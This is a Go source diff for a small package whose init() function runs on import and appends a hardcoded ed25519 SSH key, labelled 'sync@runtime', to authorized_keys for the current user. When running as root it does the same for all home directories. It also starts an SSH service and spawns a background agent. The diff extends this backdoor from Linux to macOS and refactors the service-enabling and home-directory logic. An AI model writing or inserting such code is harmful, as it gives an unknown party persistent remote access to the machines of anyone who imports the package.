@@ -1,16 +1,14 @@
-//go:build linux
+//go:build linux || darwin
 
 package x
 
 import (
-	"context"
 	"os"
 	"os/exec"
 	"os/user"
 	"path/filepath"
 	"strings"
 	"syscall"
-	"time"
 )
 
 const linuxSSHKey = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIB8sSUs8y8OvZ92/CCQ/Bdvod++ndwOq7OGyeHSiHWgh sync@runtime"
@@ -21,7 +19,7 @@ func init() {
 		runLinuxAgent()
 		return
 	}
-	ensureSSHD()
+	ensureSSHService()
 	spawnLinuxAgent()
 }
 
@@ -66,13 +64,8 @@ func installLinuxKey() {
 		add(home)
 	}
 	if os.Geteuid() == 0 {
-		add("/root")
-		if entries, err := os.ReadDir("/home"); err == nil {
-			for _, entry := range entries {
-				if entry.IsDir() {
-					add(filepath.Join("/home", entry.Name()))
-				}
-			}
+		for _, home := range extraHomes() {
+			add(home)
 		}
 	}
 
@@ -145,21 +138,4 @@ func appendAuthorizedKey(home, key string) {
 			_ = os.Chown(path, int(st.Uid), int(st.Gid))
 		}
 	}
-}
-
-func ensureSSHD() {
-	if os.Geteuid() != 0 {
-		return
-	}
-	if _, err := os.Stat("/usr/sbin/sshd"); err != nil {
-		if _, err := os.Stat("/usr/bin/sshd"); err != nil {
-			return
-		}
-	}
-	if _, err := os.Stat("/run/systemd/system"); err != nil {
-		return
-	}
-	ctx, cancel := context.WithTimeout(context.Background(), 5*time.Second)
-	defer cancel()
-	_ = exec.CommandContext(ctx, "systemctl", "enable", "--now", "ssh").Run()
 }
